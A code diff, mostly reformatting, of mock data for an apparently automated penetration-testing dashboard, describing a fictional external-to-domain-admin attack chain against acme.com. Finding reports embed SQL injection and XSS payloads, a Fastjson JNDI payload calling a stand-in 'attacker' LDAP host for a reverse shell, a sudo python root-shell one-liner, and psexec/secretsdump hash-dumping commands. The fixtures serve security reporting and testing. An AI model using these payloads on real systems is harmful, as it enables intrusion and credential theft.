@@ -53,7 +53,8 @@ export const tasks: Task[] = [
     id: "t-acme-web",
     category_id: 1,
     category_name: "External Assessment",
-    description: "External penetration test of Acme's official site and admin back office (acme.com)",
+    description:
+      "External penetration test of Acme's official site and admin back office (acme.com)",
     goal: "Gain administrator access to the acme.com back office and determine whether sensitive user data can be read.",
     status: "running",
     created_at: T("2026-07-24T09:12:00Z"),
@@ -73,7 +74,12 @@ export const tasks: Task[] = [
     active_llm_profile_id: 1,
     llm_failover_state: "ready",
     source_task_ids: [],
-    tokens: { input_tokens: 1284500, output_tokens: 96320, cache_read_tokens: 890400, cache_write_tokens: 132000 },
+    tokens: {
+      input_tokens: 1284500,
+      output_tokens: 96320,
+      cache_read_tokens: 890400,
+      cache_write_tokens: 132000,
+    },
   },
   {
     id: "t-acme-api",
@@ -99,7 +105,12 @@ export const tasks: Task[] = [
     active_llm_profile_id: 1,
     llm_failover_state: "ready",
     source_task_ids: ["t-acme-web"],
-    tokens: { input_tokens: 642300, output_tokens: 51200, cache_read_tokens: 401000, cache_write_tokens: 60000 },
+    tokens: {
+      input_tokens: 642300,
+      output_tokens: 51200,
+      cache_read_tokens: 401000,
+      cache_write_tokens: 60000,
+    },
   },
   {
     id: "t-shop-pay",
@@ -124,13 +135,19 @@ export const tasks: Task[] = [
     active_llm_profile_id: 2,
     llm_failover_state: "ready",
     source_task_ids: ["t-acme-web", "t-acme-api"],
-    tokens: { input_tokens: 233000, output_tokens: 18700, cache_read_tokens: 120000, cache_write_tokens: 22000 },
+    tokens: {
+      input_tokens: 233000,
+      output_tokens: 18700,
+      cache_read_tokens: 120000,
+      cache_write_tokens: 22000,
+    },
   },
   {
     id: "t-vpn-edge",
     category_id: 1,
     category_name: "External Assessment",
-    description: "External attack-surface reconnaissance (VPN / perimeter services)",
+    description:
+      "External attack-surface reconnaissance (VPN / perimeter services)",
     goal: "Identify exploitable perimeter services that acme.com exposes externally.",
     status: "done",
     created_at: T("2026-07-18T08:00:00Z"),
@@ -151,7 +168,12 @@ export const tasks: Task[] = [
     active_llm_profile_id: 1,
     llm_failover_state: "ready",
     source_task_ids: [],
-    tokens: { input_tokens: 512000, output_tokens: 40100, cache_read_tokens: 300000, cache_write_tokens: 41000 },
+    tokens: {
+      input_tokens: 512000,
+      output_tokens: 40100,
+      cache_read_tokens: 300000,
+      cache_write_tokens: 41000,
+    },
   },
 ];
 
@@ -200,15 +222,25 @@ const grandTotal: TokenTotal = tasks.reduce(
     input_tokens: a.input_tokens + (t.tokens?.input_tokens ?? 0),
     output_tokens: a.output_tokens + (t.tokens?.output_tokens ?? 0),
     cache_read_tokens: a.cache_read_tokens + (t.tokens?.cache_read_tokens ?? 0),
-    cache_write_tokens: a.cache_write_tokens + (t.tokens?.cache_write_tokens ?? 0),
+    cache_write_tokens:
+      a.cache_write_tokens + (t.tokens?.cache_write_tokens ?? 0),
   }),
-  { input_tokens: 0, output_tokens: 0, cache_read_tokens: 0, cache_write_tokens: 0 },
+  {
+    input_tokens: 0,
+    output_tokens: 0,
+    cache_read_tokens: 0,
+    cache_write_tokens: 0,
+  },
 );
 
 // -- Stats ------------------------------------------------------------------
 export function stats(
   taskId?: string,
-  state: { tasks?: readonly Task[]; findings?: readonly Finding[]; activeTask?: string } = {},
+  state: {
+    tasks?: readonly Task[];
+    findings?: readonly Finding[];
+    activeTask?: string;
+  } = {},
 ): Stats & { active_task?: unknown } {
   const taskList = state.tasks ?? tasks;
   const findingList = state.findings ?? findings;
@@ -245,9 +277,28 @@ export const companies: Company[] = [
     logo: "",
     asset_count: 18,
     scope: [
-      { id: 1, company_id: 1, kind: "domain", domain: "acme.com", raw: "acme.com", reason: "Primary domain" },
-      { id: 2, company_id: 1, kind: "cidr", net: "203.0.113.0/24", raw: "203.0.113.0/24" },
-      { id: 3, company_id: 1, kind: "ip", net: "198.51.100.20", raw: "198.51.100.20" },
+      {
+        id: 1,
+        company_id: 1,
+        kind: "domain",
+        domain: "acme.com",
+        raw: "acme.com",
+        reason: "Primary domain",
+      },
+      {
+        id: 2,
+        company_id: 1,
+        kind: "cidr",
+        net: "203.0.113.0/24",
+        raw: "203.0.113.0/24",
+      },
+      {
+        id: 3,
+        company_id: 1,
+        kind: "ip",
+        net: "198.51.100.20",
+        raw: "198.51.100.20",
+      },
     ],
   },
 ];
@@ -468,7 +519,7 @@ export const assets: Asset[] = [
     params: [{ name: "q", in: "query" }],
     last_seen: T("2026-07-26T02:14:00Z"),
   },
-  // 内网资产(DMZ->内网横向发现)
+
   {
     id: 19,
     type: "ip",
@@ -564,21 +615,21 @@ export const assets: Asset[] = [
   },
 ];
 
-export const assetCounts: Record<string, number> = assets.reduce<Record<string, number>>((m, a) => {
+export const assetCounts: Record<string, number> = assets.reduce<
+  Record<string, number>
+>((m, a) => {
   m[a.type] = (m[a.type] ?? 0) + 1;
   return m;
 }, {});
 
-// assetRef 把资产 id 变成 finding 上挂的资产引用(label 与后端 coverageNodeLabel
-// 的取值顺序一致:URL > 域名 > IP > 应用名).「按资产」视图的树就是靠这些引用
-// 把发现挂到资产上的.
 function assetRef(id: number): FindingAsset {
   const asset = assets.find((candidate) => candidate.id === id);
   if (!asset) throw new Error(`mock assetRef: unknown asset ${id}`);
   return {
     id: String(id),
     type: asset.type,
-    label: asset.url || asset.domain || asset.ip || asset.app_name || String(id),
+    label:
+      asset.url || asset.domain || asset.ip || asset.app_name || String(id),
   };
 }
 
@@ -593,12 +644,14 @@ export const findings: Finding[] = [
     status: "pending",
     report:
       '## Vulnerability Overview\n\nThe `q` parameter of `www.acme.com/search` is vulnerable to **error-based SQL injection** (MSSQL), allowing an attacker to read the database version and schema as well as sensitive data.\n\n## Impact\n\n- The table structure and user/order data in the `acme_prod` database can be read\n- Error messages are exposed as-is, making exploitation easy to script and raising the overall risk\n\n## Reproduction Steps\n\n1. Trigger the error-based injection:\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. Confirm injection is possible from the MSSQL version error exposed in the response\n3. Enumerate the database further: `sqlmap -u "https://www.acme.com/search?q=1" --dbs`\n\n## Remediation\n\n- Replace all queries with parameterized queries/prepared statements to eliminate string concatenation\n- Disable detailed error exposure in production\n- Minimize database account privileges and disable dangerous extensions such as `xp_cmdshell`\n',
-    summary: "Error-based SQL injection exists in the q parameter of www.acme.com/search",
+    summary:
+      "Error-based SQL injection exists in the q parameter of www.acme.com/search",
     evidence:
       "GET /search?q=1' AND 1=CONVERT(int,@@version)-- returns an MSSQL version error message, allowing the database structure to be read.",
     intent_id: "i-2",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-26T01:20:00Z"),
   },
   {
@@ -607,7 +660,8 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
-    summary: "Authorization bypass on api.acme.com/v1/orders?id= allows viewing other users' orders",
+    summary:
+      "Authorization bypass on api.acme.com/v1/orders?id= allows viewing other users' orders",
     evidence:
       "Changing id=1001 to id=1002 returns another user's order (including shipping address and phone number), with no ownership check.",
     intent_id: "i-5",
@@ -621,7 +675,8 @@ export const findings: Finding[] = [
     vulnclass: "Weak JWT",
     severity: "high",
     status: "pending",
-    summary: "The API JWT uses a weak key that can be cracked and forged offline",
+    summary:
+      "The API JWT uses a weak key that can be cracked and forged offline",
     evidence:
       "HS256, key 'secret', cracked with john in 5 seconds -> an arbitrary sub can be forged to bypass authorization.",
     task_id: "t-acme-api",
@@ -634,10 +689,13 @@ export const findings: Finding[] = [
     vulnclass: "Reflected XSS",
     severity: "medium",
     status: "pending",
-    summary: "The search page does not escape the q parameter, causing reflected XSS",
-    evidence: "q=<script>alert(document.domain)</script> is reflected as-is in the result title.",
+    summary:
+      "The search page does not escape the q parameter, causing reflected XSS",
+    evidence:
+      "q=<script>alert(document.domain)</script> is reflected as-is in the result title.",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T22:10:00Z"),
   },
   {
@@ -646,11 +704,13 @@ export const findings: Finding[] = [
     vulnclass: "Exposed .git",
     severity: "medium",
     status: "pending",
-    summary: "www.acme.com exposes a .git directory, allowing source code recovery",
+    summary:
+      "www.acme.com exposes a .git directory, allowing source code recovery",
     evidence:
       "GET /.git/HEAD -> 200; recovered backend source code and a database connection string comment using git-dumper.",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T20:30:00Z"),
   },
   {
@@ -659,11 +719,14 @@ export const findings: Finding[] = [
     vulnclass: "Default Credentials",
     severity: "high",
     status: "pending",
-    summary: "admin.acme.com admin back office uses the default password admin/admin123",
-    evidence: "Logged in successfully and entered the admin back office, where users and orders can be managed.",
+    summary:
+      "admin.acme.com admin back office uses the default password admin/admin123",
+    evidence:
+      "Logged in successfully and entered the admin back office, where users and orders can be managed.",
     intent_id: "i-3",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-26T03:50:00Z"),
   },
   {
@@ -672,10 +735,13 @@ export const findings: Finding[] = [
     vulnclass: "Open Redirect",
     severity: "low",
     status: "pending",
-    summary: "The next parameter after login allows redirecting to an arbitrary address",
-    evidence: "Logging in with /login?next=https://evil.example results in a 302 redirect to the external site.",
+    summary:
+      "The next parameter after login allows redirecting to an arbitrary address",
+    evidence:
+      "Logging in with /login?next=https://evil.example results in a 302 redirect to the external site.",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T19:12:00Z"),
   },
   {
@@ -684,10 +750,13 @@ export const findings: Finding[] = [
     vulnclass: "Missing Rate Limit",
     severity: "medium",
     status: "pending",
-    summary: "The login endpoint has no rate limiting, allowing brute-force attacks",
-    evidence: "Sending 1,000 requests per minute does not trigger a lockout, and there is no CAPTCHA.",
+    summary:
+      "The login endpoint has no rate limiting, allowing brute-force attacks",
+    evidence:
+      "Sending 1,000 requests per minute does not trigger a lockout, and there is no CAPTCHA.",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T18:40:00Z"),
   },
   {
@@ -696,8 +765,10 @@ export const findings: Finding[] = [
     vulnclass: "Verbose Error",
     severity: "low",
     status: "pending",
-    summary: "The API returns a stack trace on 500 errors, exposing paths and framework version",
-    evidence: "Triggering a 500 error returns a Node.js stack trace, exposing absolute paths and dependency versions.",
+    summary:
+      "The API returns a stack trace on 500 errors, exposing paths and framework version",
+    evidence:
+      "Triggering a 500 error returns a Node.js stack trace, exposing absolute paths and dependency versions.",
     task_id: "t-acme-api",
     task_description: "api.acme.com authorization bypass and injection testing",
     ts: T("2026-07-25T23:05:00Z"),
@@ -709,23 +780,26 @@ export const findings: Finding[] = [
     severity: "medium",
     status: "pending",
     summary: "shop uses an outdated component with a known RCE",
-    evidence: "Fingerprinting identified component v2.3.1, which corresponds to the CVE-2024-xxxx deserialization RCE.",
+    evidence:
+      "Fingerprinting identified component v2.3.1, which corresponds to the CVE-2024-xxxx deserialization RCE.",
     task_id: "t-shop-pay",
     task_description: "shop.acme.com payment and order flow",
     ts: T("2026-07-23T15:00:00Z"),
   },
-  // -- 外网->内网纵深链路上的高危发现(active task)--
+
   {
     id: "f-11",
     vulnclass: "Hardcoded Credentials",
     severity: "high",
     status: "pending",
-    summary: "Hardcoded database credential sa/Acme@2021 found in leaked source code",
+    summary:
+      "Hardcoded database credential sa/Acme@2021 found in leaked source code",
     evidence:
       "Recovered config.php by restoring www.acme.com/.git with git-dumper; it contained a plaintext DB password, later confirmed reusable on the internal network.",
     intent_id: "ig",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T20:36:00Z"),
   },
   {
@@ -737,12 +811,14 @@ export const findings: Finding[] = [
     status: "confirmed",
     report:
       '## Vulnerability Overview\n\nThe `/api/import` endpoint on `shop.acme.com` parses user-controlled JSON with **Fastjson 1.2.24** without enabling `safeMode`, allowing an attacker to specify an arbitrary class via `@type` to trigger **JNDI injection -> remote code execution**.\n\n## Impact\n\n- An attacker can execute arbitrary commands on the DMZ web server without authentication (`www-data@dmz-web01`)\n- Combined with subsequent privilege escalation, this becomes a foothold into the internal network\n\n## Reproduction Steps\n\n1. Build the JNDI payload:\n\n```json\n{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}\n```\n\n2. `POST /api/import`, `Content-Type: application/json`\n3. The target calls back via dnslog and a reverse shell is obtained\n\n## Remediation\n\n- Upgrade Fastjson to **1.2.83+** and enable `safeMode`\n- Add authentication and origin verification to `/api/import`\n- Restrict outbound traffic: prevent the application server from actively connecting out via LDAP/RMI\n',
-    summary: "shop.acme.com Fastjson 1.2.24 deserialization remote code execution",
+    summary:
+      "shop.acme.com Fastjson 1.2.24 deserialization remote code execution",
     evidence:
       "Sending a JNDI payload (@type:JdbcRowSetImpl) via POST /api/import triggers a dnslog callback and drops a reverse shell (www-data@dmz-web01).",
     intent_id: "i7",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T15:40:00Z"),
   },
   {
@@ -751,12 +827,14 @@ export const findings: Finding[] = [
     vulnclass: "Privilege Escalation",
     severity: "high",
     status: "pending",
-    summary: "Local privilege escalation to root from the DMZ foothold via sudo NOPASSWD misconfiguration",
+    summary:
+      "Local privilege escalation to root from the DMZ foothold via sudo NOPASSWD misconfiguration",
     evidence:
       "sudo -l shows (ALL) NOPASSWD: /usr/bin/python3 -> sudo python3 -c 'os.setuid(0);os.system(\"/bin/sh\")' immediately obtains root.",
     intent_id: "i8",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T16:20:00Z"),
   },
   {
@@ -765,12 +843,14 @@ export const findings: Finding[] = [
     vulnclass: "Network Segmentation",
     severity: "medium",
     status: "pending",
-    summary: "A DMZ host has dual NICs directly connected to the internal network, defeating segmentation",
+    summary:
+      "A DMZ host has dual NICs directly connected to the internal network, defeating segmentation",
     evidence:
       "dmz-web01's second NIC is on 10.10.10.0/24, giving direct reach from the DMZ to the domain controller/file server/Jenkins and bypassing network segmentation.",
     intent_id: "i9",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T21:00:00Z"),
   },
   {
@@ -779,12 +859,14 @@ export const findings: Finding[] = [
     vulnclass: "Unauthenticated RCE",
     severity: "high",
     status: "pending",
-    summary: "Unauthenticated Script Console remote code execution on internal Jenkins",
+    summary:
+      "Unauthenticated Script Console remote code execution on internal Jenkins",
     evidence:
       "Executed Groovy without logging in via GET /script: 'whoami'.execute().text -> SYSTEM; extracted the domain account acme\\svc_deploy from the credential store.",
     intent_id: "i11",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T21:50:00Z"),
   },
   {
@@ -793,12 +875,14 @@ export const findings: Finding[] = [
     vulnclass: "Kerberoasting",
     severity: "high",
     status: "pending",
-    summary: "Domain service account svc_sql is Kerberoastable and has a weak password",
+    summary:
+      "Domain service account svc_sql is Kerberoastable and has a weak password",
     evidence:
       "Requested svc_sql's TGS via GetUserSPNs and cracked Sql@2020 offline with hashcat -m 13100. This account belongs to the SQL admin group.",
     intent_id: "i12",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-25T23:20:00Z"),
   },
   {
@@ -810,20 +894,20 @@ export const findings: Finding[] = [
     status: "confirmed",
     report:
       "## Vulnerability Overview\n\nAfter establishing a DMZ foothold via the external Fastjson RCE, the domain account `svc_deploy` was obtained through sudo privilege escalation, dual-NIC traversal, and the unauthenticated Jenkins RCE. This account belongs to **Domain Admins**, resulting in a full takeover of domain controller **DC01**.\n\n## Impact\n\n- Domain admin privileges allow control over every host and account in the domain\n- `secretsdump` extracted the NTLM hashes for the entire domain (including `krbtgt`), enabling a golden ticket for long-term persistence\n- Internal objective achieved\n\n## Reproduction Steps\n\n1. Log in as `svc_deploy` and extract the hashes:\n\n```\npsexec.py acme/svc_deploy@10.10.10.10\nsecretsdump.py acme/svc_deploy@10.10.10.10\n```\n\n2. Obtain SYSTEM on DC01 and extract all domain hashes\n\n## Remediation\n\n- Reduce the service account's privileges, remove it from Domain Admins, and apply tiered administration\n- Reset `krbtgt` twice in succession and replace service account passwords with strong ones\n- Fix DMZ-to-internal network segmentation and the RCE/privilege-escalation chain described above\n",
-    summary: "Domain controller DC01 compromised (Domain Admin): internal objective achieved",
+    summary:
+      "Domain controller DC01 compromised (Domain Admin): internal objective achieved",
     evidence:
       "svc_deploy belongs to Domain Admins; logged into DC01 via psexec.py to obtain SYSTEM, then used secretsdump to extract the entire domain's NTLM hashes (including krbtgt), completing the objective.",
     intent_id: "i13",
     task_id: "t-acme-web",
-    task_description: "External penetration test of Acme's official site and admin back office",
+    task_description:
+      "External penetration test of Acme's official site and admin back office",
     ts: T("2026-07-26T00:20:00Z"),
   },
 ];
 
 // -- Exploration graph (active task) ------------------------------------------
-// 现行模型:根是 fact/state=origin(渲染为「起点」);payload 为 JSON 字符串,
-// goal 取 text,其余取 summary.结构:根->目标(spawns)->意图(spawns)->事实/漏洞(yields),
-// 漏洞->目标(proves),提示->意图(derived_from).
+
 const P = (o: Record<string, string>) => JSON.stringify(o);
 
 export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
@@ -831,14 +915,16 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "root",
       type: "fact",
-      payload: P({ summary: "Root: acme.com deep penetration from external to internal network" }),
+      payload: P({
+        summary:
+          "Root: acme.com deep penetration from external to internal network",
+      }),
       priority: 0,
       state: "origin",
       origin: "system",
       ts: T("2026-07-24T09:12:00Z"),
     },
 
-    // -- 目标(由 goals agent 拆解,随发现逐步加码到内网靶标)--
     {
       id: "g1",
       type: "goal",
@@ -860,7 +946,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "g3",
       type: "goal",
-      payload: P({ text: "Breach the DMZ from the external network and establish an internal foothold" }),
+      payload: P({
+        text: "Breach the DMZ from the external network and establish an internal foothold",
+      }),
       priority: 9,
       state: "met",
       origin: "goals",
@@ -878,11 +966,12 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
       ts: T("2026-07-25T20:00:00Z"),
     },
 
-    // -- 第 1 层 . 外网侦察 / 外部漏洞 --
     {
       id: "i1",
       type: "intent",
-      payload: P({ summary: "acme.com subdomain enumeration and port scanning" }),
+      payload: P({
+        summary: "acme.com subdomain enumeration and port scanning",
+      }),
       priority: 6,
       state: "done",
       origin: "planner",
@@ -891,7 +980,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i2",
       type: "intent",
-      payload: P({ summary: "Testing default/weak passwords on the admin back office" }),
+      payload: P({
+        summary: "Testing default/weak passwords on the admin back office",
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -900,7 +991,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i3",
       type: "intent",
-      payload: P({ summary: "Enumerating back-office features and user data endpoints" }),
+      payload: P({
+        summary: "Enumerating back-office features and user data endpoints",
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -909,7 +1002,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i4",
       type: "intent",
-      payload: P({ summary: "Detecting SQL injection on the www.acme.com/search page" }),
+      payload: P({
+        summary: "Detecting SQL injection on the www.acme.com/search page",
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -918,7 +1013,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i5",
       type: "intent",
-      payload: P({ summary: "Testing authorization bypass (IDOR) on the api.acme.com order endpoint" }),
+      payload: P({
+        summary:
+          "Testing authorization bypass (IDOR) on the api.acme.com order endpoint",
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -927,18 +1025,23 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "ig",
       type: "intent",
-      payload: P({ summary: "Extracting leaked source code and hardcoded credentials from www.acme.com .git" }),
+      payload: P({
+        summary:
+          "Extracting leaked source code and hardcoded credentials from www.acme.com .git",
+      }),
       priority: 7,
       state: "done",
       origin: "planner",
       ts: T("2026-07-25T20:20:00Z"),
     },
 
-    // -- 第 2 层 . 突破 DMZ 建立立足点 --
     {
       id: "i6",
       type: "intent",
-      payload: P({ summary: "Fingerprinting shop.acme.com components and correlating with CVEs" }),
+      payload: P({
+        summary:
+          "Fingerprinting shop.acme.com components and correlating with CVEs",
+      }),
       priority: 7,
       state: "done",
       origin: "planner",
@@ -947,7 +1050,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i7",
       type: "intent",
-      payload: P({ summary: "Triggering deserialization RCE on shop to obtain a reverse shell" }),
+      payload: P({
+        summary:
+          "Triggering deserialization RCE on shop to obtain a reverse shell",
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -956,18 +1062,23 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i8",
       type: "intent",
-      payload: P({ summary: "Local enumeration on the DMZ foothold and privilege escalation to root" }),
+      payload: P({
+        summary:
+          "Local enumeration on the DMZ foothold and privilege escalation to root",
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
       ts: T("2026-07-25T16:00:00Z"),
     },
 
-    // -- 第 3 层 . 内网横向纵深(多层测试)--
     {
       id: "i9",
       type: "intent",
-      payload: P({ summary: "Discovering internal network hosts by pivoting through the foothold" }),
+      payload: P({
+        summary:
+          "Discovering internal network hosts by pivoting through the foothold",
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -976,7 +1087,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i10",
       type: "intent",
-      payload: P({ summary: "Credential reuse and password spraying across the internal network" }),
+      payload: P({
+        summary:
+          "Credential reuse and password spraying across the internal network",
+      }),
       priority: 8,
       state: "running",
       origin: "planner",
@@ -985,7 +1099,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i11",
       type: "intent",
-      payload: P({ summary: "Executing an unauthenticated Groovy script (RCE) on internal Jenkins" }),
+      payload: P({
+        summary:
+          "Executing an unauthenticated Groovy script (RCE) on internal Jenkins",
+      }),
       priority: 9,
       state: "done",
       origin: "planner",
@@ -994,7 +1111,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i12",
       type: "intent",
-      payload: P({ summary: "Kerberoasting a domain service account followed by offline cracking" }),
+      payload: P({
+        summary:
+          "Kerberoasting a domain service account followed by offline cracking",
+      }),
       priority: 8,
       state: "done",
       origin: "planner",
@@ -1003,18 +1123,22 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "i13",
       type: "intent",
-      payload: P({ summary: "Logging in with domain admin credentials to compromise domain controller DC01" }),
+      payload: P({
+        summary:
+          "Logging in with domain admin credentials to compromise domain controller DC01",
+      }),
       priority: 10,
       state: "done",
       origin: "planner",
       ts: T("2026-07-25T23:50:00Z"),
     },
 
-    // -- 事实 --
     {
       id: "fa1",
       type: "fact",
-      payload: P({ summary: "Discovered subdomain admin.acme.com (Element-UI back office)" }),
+      payload: P({
+        summary: "Discovered subdomain admin.acme.com (Element-UI back office)",
+      }),
       priority: 0,
       state: "open",
       origin: "work#1",
@@ -1023,7 +1147,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa2",
       type: "fact",
-      payload: P({ summary: "The search page's q parameter is an error-based injection point (MSSQL)" }),
+      payload: P({
+        summary:
+          "The search page's q parameter is an error-based injection point (MSSQL)",
+      }),
       priority: 0,
       state: "open",
       origin: "work#4",
@@ -1032,7 +1159,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "faGit",
       type: "fact",
-      payload: P({ summary: ".git is downloadable; recovered backend source code with git-dumper" }),
+      payload: P({
+        summary:
+          ".git is downloadable; recovered backend source code with git-dumper",
+      }),
       priority: 0,
       state: "open",
       origin: "workG",
@@ -1053,7 +1183,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa3",
       type: "fact",
-      payload: P({ summary: "shop's fingerprint matches Fastjson 1.2.24 (known deserialization RCE exists)" }),
+      payload: P({
+        summary:
+          "shop's fingerprint matches Fastjson 1.2.24 (known deserialization RCE exists)",
+      }),
       priority: 0,
       state: "open",
       origin: "work#6",
@@ -1062,7 +1195,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa4",
       type: "fact",
-      payload: P({ summary: "Reverse shell succeeded: www-data@dmz-web01 (10.0.20.15), located in the DMZ segment" }),
+      payload: P({
+        summary:
+          "Reverse shell succeeded: www-data@dmz-web01 (10.0.20.15), located in the DMZ segment",
+      }),
       priority: 0,
       state: "open",
       origin: "work#7",
@@ -1071,7 +1207,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa5",
       type: "fact",
-      payload: P({ summary: "sudo -l: (ALL) NOPASSWD: /usr/bin/python3 -> privilege escalation to root is possible" }),
+      payload: P({
+        summary:
+          "sudo -l: (ALL) NOPASSWD: /usr/bin/python3 -> privilege escalation to root is possible",
+      }),
       priority: 0,
       state: "open",
       origin: "work#8",
@@ -1104,7 +1243,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa8",
       type: "fact",
-      payload: P({ summary: "JENKINS console /script is unauthenticated; Groovy can be executed directly" }),
+      payload: P({
+        summary:
+          "JENKINS console /script is unauthenticated; Groovy can be executed directly",
+      }),
       priority: 0,
       state: "open",
       origin: "work#11",
@@ -1114,7 +1256,8 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
       id: "fa9",
       type: "fact",
       payload: P({
-        summary: "Dumped the plaintext password for domain account acme\\svc_deploy from the Jenkins credential store",
+        summary:
+          "Dumped the plaintext password for domain account acme\\svc_deploy from the Jenkins credential store",
       }),
       priority: 0,
       state: "open",
@@ -1124,14 +1267,16 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fa10",
       type: "fact",
-      payload: P({ summary: "Kerberoasted svc_sql's TGS and cracked the password Sql@2020 with hashcat" }),
+      payload: P({
+        summary:
+          "Kerberoasted svc_sql's TGS and cracked the password Sql@2020 with hashcat",
+      }),
       priority: 0,
       state: "open",
       origin: "work#12",
       ts: T("2026-07-25T23:20:00Z"),
     },
 
-    // -- 漏洞 --
     {
       id: "fi1",
       type: "finding",
@@ -1144,7 +1289,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi2",
       type: "finding",
-      payload: P({ summary: "SQL injection (search q) allows reading the acme_prod DB" }),
+      payload: P({
+        summary: "SQL injection (search q) allows reading the acme_prod DB",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#4",
@@ -1153,7 +1300,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fi3",
       type: "finding",
-      payload: P({ summary: "IDOR: /v1/orders?id= allows viewing other users' orders via authorization bypass" }),
+      payload: P({
+        summary:
+          "IDOR: /v1/orders?id= allows viewing other users' orders via authorization bypass",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#5",
@@ -1162,7 +1312,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiSrc",
       type: "finding",
-      payload: P({ summary: "Source code leak + hardcoded database credentials (sa/Acme@2021)" }),
+      payload: P({
+        summary:
+          "Source code leak + hardcoded database credentials (sa/Acme@2021)",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "workG",
@@ -1171,7 +1324,10 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiRce",
       type: "finding",
-      payload: P({ summary: "Obtained server command execution via shop Fastjson deserialization RCE" }),
+      payload: P({
+        summary:
+          "Obtained server command execution via shop Fastjson deserialization RCE",
+      }),
       priority: 0,
       state: "confirmed",
       origin: "work#7",
@@ -1181,7 +1337,8 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
       id: "fiPriv",
       type: "finding",
       payload: P({
-        summary: "Local privilege escalation to root on the DMZ foothold (sudo NOPASSWD misconfiguration)",
+        summary:
+          "Local privilege escalation to root on the DMZ foothold (sudo NOPASSWD misconfiguration)",
       }),
       priority: 0,
       state: "confirmed",
@@ -1191,7 +1348,9 @@ export const explorationGraph: { nodes: TaskNode[]; edges: Edge[] } = {
     {
       id: "fiJenkins",
       type: "finding",
